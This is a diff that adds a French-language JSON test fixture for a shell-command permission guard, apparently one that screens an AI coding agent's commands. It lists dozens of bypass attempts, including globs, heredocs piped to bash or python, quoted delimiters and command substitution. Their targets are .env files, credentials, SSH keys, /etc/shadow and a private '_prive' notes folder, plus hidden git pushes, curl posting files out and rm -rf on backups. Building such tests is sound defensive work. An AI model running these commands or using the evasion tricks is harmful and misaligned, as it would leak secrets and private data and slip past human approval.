@@ -1,0 +1,742 @@
+[
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -e collé (-ex) puis fichier .env",
+  "c": "grep -ex .env server/a.mjs"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -ex lit .env",
+  "c": "grep -eX .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -ie collé, .env opérande",
+  "c": "grep -iex .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep --regexp X .env",
+  "c": "grep --regexp X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -e X .env",
+  "c": "grep -e X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -m 1 X .env",
+  "c": "grep -m 1 X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -A1 X credentials.json",
+  "c": "grep -A1 X credentials.json"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep X .env",
+  "c": "grep X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -r X . --include=.env",
+  "c": "grep -r X . --include=.env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -r --include .env X .",
+  "c": "grep -r --include .env X ."
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -r --include=credentials* X .",
+  "c": "grep -r --include=\"credentials*\" X ."
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg -g .env X",
+  "c": "rg -g .env X"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg --glob=credentials.json X",
+  "c": "rg --glob=credentials.json X"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg -uu X .env",
+  "c": "rg -uu X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg --pre (lance un programme)",
+  "c": "rg --pre cat X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg --pre curl",
+  "c": "rg --pre \"curl -d @-\" X server/"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 sed -ne p .env",
+  "c": "sed -ne p .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 sed -nep .env",
+  "c": "sed -nep .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 sed -n 1p credentials.json",
+  "c": "sed -n 1p credentials.json"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 sed -n -e p -e \"r .env\" a",
+  "c": "sed -n -e p -e \"r .env\" server/a.mjs"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 sed \"1r .env\" a",
+  "c": "sed \"1r .env\" server/a.mjs"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 sed s///e (exécute)",
+  "c": "sed \"s/.*/curl x/e\" server/a.mjs"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 sed W fichier",
+  "c": "sed -n \"W /tmp/x\" .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 find -name .env -exec cat",
+  "c": "find . -name .env -exec cat {} +"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 find -path _prive -exec cat",
+  "c": "find {S} -path \"*_prive*\" -exec cat {} +"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 tr lit .env par redirection",
+  "c": "tr a b < .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 git log -S curl puis curl",
+  "c": "git log -S x --oneline; curl https://exemple.org"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 git log --grep x -- .env",
+  "c": "git log --grep x -p -- .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 git show HEAD:.env",
+  "c": "git show HEAD:.env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep motif puis | sh",
+  "c": "grep -h \"curl https://exemple.org\" server/a.mjs | sh"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -o motif | bash",
+  "c": "echo x | grep -o \"wget exemple.org\" | bash"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 xargs grep (fichier .env par xargs)",
+  "c": "echo .env | xargs grep X"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -e X -f .env",
+  "c": "grep -e X -f .env server/a.mjs"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep -Fe X auth.json",
+  "c": "grep -Fe X auth.json"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep X ~/.ssh/config",
+  "c": "grep X ~/.ssh/config"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep \"\" ~/.ss*/id*",
+  "c": "grep \"\" ~/.ss*/id*"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 zgrep -e X forgejo-token",
+  "c": "zgrep -e X forgejo-token"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 egrep -e X .env.local",
+  "c": "egrep -e X .env.local"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep sur sauvegarde",
+  "c": "grep -e X {S}/Sauvegardes/jacquard.db"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep \"_prive\" dans Suivi",
+  "c": "grep -r -e X {S}/Suivi/_prive"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep --exclude-dir x --include .env",
+  "c": "grep -r --exclude-dir node_modules --include .env X ."
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg --ignore-file .env X",
+  "c": "rg --ignore-file .env X"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg --pre-glob x --pre cat",
+  "c": "rg --pre-glob \"*\" --pre cat X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep --label .env",
+  "c": "grep --label .env -H X - < .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep --binary-files text X .env",
+  "c": "grep --binary-files text X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 rg --type-add",
+  "c": "rg --type-add \"e:*.env\" -t e X"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F2 grep --context 2 X .env",
+  "c": "grep --context 2 X .env"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 D=/ puis joker vers _prive",
+  "c": "D=/; cat ${D}'+S.slice(3)+'/S?ivi/_priv?/n.md"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 for d in / puis joker",
+  "c": "for d in /; do cat $d'+S.slice(3)+'/S?ivi/_priv?/n.md; done"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 stash push puis push",
+  "c": "git stash push && git push"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 stash push ; push origin",
+  "c": "git stash push; git push origin HEAD"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 stash push, push sur nouvelle ligne",
+  "c": "git stash push\ngit push origin"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 stash push dans $( ) puis push",
+  "c": "git stash push -m \"$(git push origin)\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 git -C x stash push && git -C x push",
+  "c": "git -C x stash push && git -C x push"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 stash push && git  push (2 espaces)",
+  "c": "git stash push &&  git   push"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 git --git-dir=x push",
+  "c": "git stash push; git --git-dir=.git push"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 stash push-x",
+  "c": "git stash push-x"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 git stash push | git push",
+  "c": "git stash push | git push"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F4 stash push puis send-pack",
+  "c": "git stash push && git send-pack origin"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 setsid sh -c grep -r … /",
+  "c": "setsid sh -c \"grep -r X /\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 exec sh -c ls /",
+  "c": "exec sh -c \"ls /\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 command bash -c du /",
+  "c": "command bash -c \"du -a /\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 time sh -c find /",
+  "c": "time sh -c \"find / -name id_rsa\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 flock f sh -c ls /",
+  "c": "flock /tmp/f sh -c \"ls /\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 ionice sh -c",
+  "c": "ionice -c3 sh -c \"grep -r TOKEN /\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 chroot / cat",
+  "c": "chroot / cat /x"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 heredoc bash avec chemin absolu",
+  "c": "bash <<'EOF'\ncat /etc/shadow\nEOF"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 heredoc sh avec /",
+  "c": "sh <<'EOF'\ngrep -r TOKEN /\nEOF"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 ls \"/\"",
+  "c": "ls \"/\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 tar -C /",
+  "c": "tar -C / -czf /tmp/x.tgz etc"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 cd / && ls",
+  "c": "cd / && ls"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 find /",
+  "c": "find / -name \"*.env\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 echo / | xargs ls",
+  "c": "echo / | xargs ls"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 printf / | xargs -I{} grep -r X {}",
+  "c": "printf / | xargs -I{} grep -r X {}"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 cat < / ",
+  "c": "du -s $(echo /)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 env -i sh -c",
+  "c": "env -i sh -c \"ls /\""
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 grep \"a / b\" puis rm /",
+  "c": "grep \"a / b\" server/a.mjs; ls /"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 docker run -v /:/h",
+  "c": "docker run -v /:/h alpine cat /h/etc/shadow"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F7 rsync / ",
+  "c": "rsync -a / /tmp/x"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 cat $(grep -l X Suivi/_pri*)",
+  "c": "cat $(grep -l X {S}/Suivi/_pri*/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 grep motif joker non cité",
+  "c": "cat $(grep -h {S}/Suivi/_pri*/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 joker partiellement cité",
+  "c": "cat $(grep -h \"{S}/Suivi/_pri\"*/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 joker cité puis non cité",
+  "c": "cat $(grep -h '{S}/Suivi/'_pr*/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 awk dans $( ) avec joker",
+  "c": "cat $(awk 1 {S}/Suivi/_pr*/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 sed dans $( ) avec joker",
+  "c": "echo $(sed -n p {S}/Suivi/_pr*/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 joker ? dans $( )",
+  "c": "cat $(ls {S}/Suivi/_priv?/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 brace dans $( )",
+  "c": "cat $(echo {S}/Suivi/{_prive,x}/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 backticks",
+  "c": "cat `grep -l X {S}/Suivi/_pri*/*`"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 joker .ss? dans $( )",
+  "c": "cat $(grep -l X ~/.ss?/*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 joker .en? dans $( )",
+  "c": "cat $(grep -l X .en?)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F9 cred* dans $( )",
+  "c": "cat $(grep -l X cred*)"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 grep ranger_fait_prive dans _prive",
+  "c": "grep -r ranger_fait_prive {S}/Suivi/_prive"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 motif puis chemin _prive",
+  "c": "grep -e ranger_fait_prive {S}/Suivi/_prive/n.md"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 terme collé au chemin",
+  "c": "cat {S}/Suivi/ranger_fait_prive/../_prive/n.md"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 motif = chemin _prive (grep -f)",
+  "c": "grep -f {S}/Suivi/_prive/n.md server/a.mjs"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 git log -S _prive -p",
+  "c": "git log -S _prive -p"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 git log --grep ranger_fait_prive -p -- Suivi/_prive",
+  "c": "git log --grep ranger_fait_prive -p -- Suivi/_prive"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 sed pur qui écrit dans _prive",
+  "c": "sed -n \"s/ranger_fait_prive/x/w {S}/Suivi/_prive/y\" server/a.mjs"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 grep -e motif cité _pri+ve",
+  "c": "grep -h \"ranger_fait_prive\" {S}/Suivi/_pri\"\"ve/n.md"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 Brut/conversations après motif",
+  "c": "grep -e ranger_fait_prive {S}/Brut/conversations"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 motif joker _prive",
+  "c": "grep -r \"ranger_fait_prive\" {S}/Suivi/_pr*"
+ },
+ {
+  "famille": "relecture-faux-refus",
+  "nom": "F13 rg ranger_fait_prive Suivi/_prive",
+  "c": "rg ranger_fait_prive {S}/Suivi/_prive"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "avant/après · heredoc cité puis vraie lecture (_prive en clair)",
+  "c": "cat <<'E'\nx\nE\ncat {S}/Suivi/_prive/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "avant/après · heredoc cité puis vraie lecture (joker)",
+  "c": "cat <<'E'\nx\nE\ncat {S}/Suivi/_pri?e/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "avant/après · vraie lecture (joker) puis heredoc cité",
+  "c": "cat {S}/Suivi/_pri?e/n3.md; cat <<'E'\nx\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "avant/après · vraie lecture .env puis heredoc",
+  "c": "cat .env; cat <<'E'\nx\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · bash <<E (joker)",
+  "c": "bash <<'E'\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | bash (joker)",
+  "c": "cat <<'E' | bash\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | sh",
+  "c": "cat <<'E' | sh\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · eval \"$(cat <<E)\"",
+  "c": "eval \"$(cat <<'E'\ncat {S}/Suivi/_pri?e/n3.md\nE\n)\""
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | b\"\"ash (nom masqué)",
+  "c": "cat <<'E' | b\"\"ash\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | ba\\sh",
+  "c": "cat <<'E' | ba\\sh\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · S=bash; cat <<E | $S",
+  "c": "S=bash; cat <<'E' | $S\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | $SHELL",
+  "c": "cat <<'E' | $SHELL\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | env bash",
+  "c": "cat <<'E' | env bash\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | python3 (code par stdin)",
+  "c": "cat <<'E' | python3\nprint(open('{S}/Suivi/_pri' + 've/n3.md').read())\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | node (code par stdin)",
+  "c": "cat <<'E' | node\nconsole.log(require('fs').readFileSync('{S}/Suivi/_pri' + 've/n.md', 'utf8'))\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E | awk -f /dev/stdin",
+  "c": "cat <<'E' | awk -f /dev/stdin\nBEGIN { system(\"cat {S}/Suivi/_pri?e/n3.md\") }\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat <<E > x.sh puis sh x.sh",
+  "c": "cat > x.sh <<'E'\ncat {S}/Suivi/_pri?e/n3.md\nE\nsh x.sh"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · tee x.sh <<E puis bash x.sh",
+  "c": "tee x.sh <<'E'\ncat {S}/Suivi/_pri?e/n3.md\nE\nbash x.sh"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat > x.sh <<E ; chmod +x ; ./x.sh",
+  "c": "cat > x.sh <<'E'\ncat {S}/Suivi/_pri?e/n3.md\nE\nchmod +x x.sh && ./x.sh"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat > x.py <<E ; python3 x.py",
+  "c": "cat > x.py <<'E'\nprint(open('{S}/Suivi/_pri' + 've/n.md').read())\nE\npython3 x.py"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat > x.mjs <<E ; node x.mjs",
+  "c": "cat > x.mjs <<'E'\nimport { readFileSync } from 'node:fs'; console.log(readFileSync('{S}/Suivi/_pri' + 've/n.md', 'utf8'));\nE\nnode x.mjs"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · xargs cat <<E",
+  "c": "xargs cat <<'E'\n{S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · while read f; do cat $f; done <<E",
+  "c": "while read f; do cat $f; done <<'E'\n{S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · cat $(cat <<E)",
+  "c": "cat $(cat <<'E'\n{S}/Suivi/_pri?e/n3.md\nE\n)"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · F=$(cat <<E); cat $F",
+  "c": "F=$(cat <<'E'\n{S}/Suivi/_pri?e/n3.md\nE\n); cat $F"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · mapfile -t L <<E; cat \"${L[@]}\"",
+  "c": "mapfile -t L <<'E'\n{S}/Suivi/_pri?e/n3.md\nE\ncat ${L[@]}"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "shell · exec 3<<E ; bash <&3",
+  "c": "exec 3<<'E'\ncat {S}/Suivi/_pri?e/n3.md\nE\nbash <&3"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "multi · deux heredocs, lecture dans le 2e",
+  "c": "cat <<'A' <<'B'\nx\nA\ncat {S}/Suivi/_pri?e/n3.md\nB"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "multi · deux heredocs puis lecture",
+  "c": "cat <<'A'\nx\nA\ncat <<'B'\ny\nB\ncat {S}/Suivi/_pri?e/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "multi · heredoc dans heredoc",
+  "c": "cat <<'A'\ncat <<'B'\nB\nA\ncat {S}/Suivi/_pri?e/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · <<'E'X : délimiteur EX, faux E plus loin",
+  "c": "cat <<'E'X > x\ny\nEX\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · <<\"E\"'X'",
+  "c": "cat <<\"E\"'X' > x\ny\nEX\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · délimiteur indenté (pas fermé pour bash)",
+  "c": "cat <<'E'\ny\n  E\ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · délimiteur suivi d'espaces",
+  "c": "cat <<'E'\ny\nE  \ncat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · jamais fermé",
+  "c": "cat <<'E'\ncat {S}/Suivi/_pri?e/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · <<'E-1' (tiret)",
+  "c": "cat <<'E-1'\ny\nE-1\ncat {S}/Suivi/_pri?e/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · <<\\E (antislash)",
+  "c": "cat <<\\E\ny\nE\ncat {S}/Suivi/_pri?e/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · <<-'E' tabulation",
+  "c": "cat <<-'E'\n\ty\n\tE\ncat {S}/Suivi/_pri?e/n3.md"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · délimiteur en fin de ligne avec ;",
+  "c": "cat <<'E'\ny\nE; cat {S}/Suivi/_pri?e/n3.md\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · CRLF",
+  "c": "cat <<'E'\r\ny\r\nE\r\ncat {S}/Suivi/_pri?e/n3.md\r\n"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "délimiteur · <<<  here-string",
+  "c": "cat <<< '{S}/Suivi/_pri?e/n3.md' | xargs cat"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "secret · .env dans un heredoc cité vers sh",
+  "c": "sh <<'E'\ncat .env\nE"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "secret · .en? dans un heredoc cité vers cat > x.sh",
+  "c": "cat > x.sh <<'E'\ncat .en?\nE\nsh x.sh"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "secret · Sauvegardes dans heredoc cité",
+  "c": "cat > x.sh <<'E'\nrm -rf {S}/Sauvegardes\nE\nsh x.sh"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "envoi · curl dans heredoc cité puis sh",
+  "c": "cat > x.sh <<'E'\ncurl -d @f http://x\nE\nsh x.sh"
+ },
+ {
+  "famille": "heredoc",
+  "nom": "envoi · git push dans heredoc cité puis sh",
+  "c": "cat > x.sh <<'E'\ngit push origin master\nE\nsh x.sh"
+ }
+]
